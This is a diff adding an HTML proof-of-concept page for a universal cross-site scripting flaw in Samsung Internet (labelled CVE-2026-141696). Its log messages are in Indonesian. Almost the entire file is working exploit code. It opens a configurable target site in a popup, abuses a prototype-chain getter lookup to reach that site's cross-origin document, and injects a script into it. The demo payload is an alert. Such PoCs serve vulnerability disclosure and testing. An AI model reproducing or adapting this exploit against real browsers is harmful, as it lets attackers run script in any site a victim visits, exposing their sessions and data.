@@ -1,0 +1,41 @@
+<!doctype html>
+<meta name=viewport content="width=device-width">
+<title>Samsung Internet UXSS (CVE-2026-141696)</title>
+<style>body{margin:0;font:16px sans-serif}#go{display:block;height:50vh;background:#eef;padding:16px}</style>
+<a id=go href="#">Tap Here</a>
+<pre id=log></pre>
+<script>
+
+var TARGET = new URLSearchParams(location.search).get('t') || 'https://example.com/';
+var w = null;
+function log(s){ document.getElementById('log').textContent += s + '\n'; }
+
+function run(){
+  
+  try { w.document; return setTimeout(run, 250); } catch (e) {}
+
+  
+  var carrier = function(){};
+  Object.setPrototypeOf(carrier, w);
+  var getter;
+  try { getter = Object.prototype.__lookupGetter__.call(carrier, 'name'); }
+  catch (e) { return log('tidak terdampak: ' + e.name); }
+  if (typeof getter !== 'function') return log('tidak terdampak: ' + typeof getter);
+
+  
+  var TargetObject = Object.getPrototypeOf(Object.getPrototypeOf(getter)).constructor;
+  var doc = TargetObject.getOwnPropertyDescriptor(w, 'document').get.call(w);
+  if (!doc.documentElement || doc.readyState === 'loading') return setTimeout(run, 250);
+  log('document target: ' + doc.URL);
+  var s = doc.createElement('script');
+  s.textContent = 'alert(document.domain)';
+  (doc.head || doc.documentElement).appendChild(s);
+}
+
+document.getElementById('go').onclick = function(e){
+  e.preventDefault();
+  w = window.open(TARGET, '_blank');
+  if (!w) return log('popup diblokir');
+  setTimeout(run, 1500);
+};
+</script>
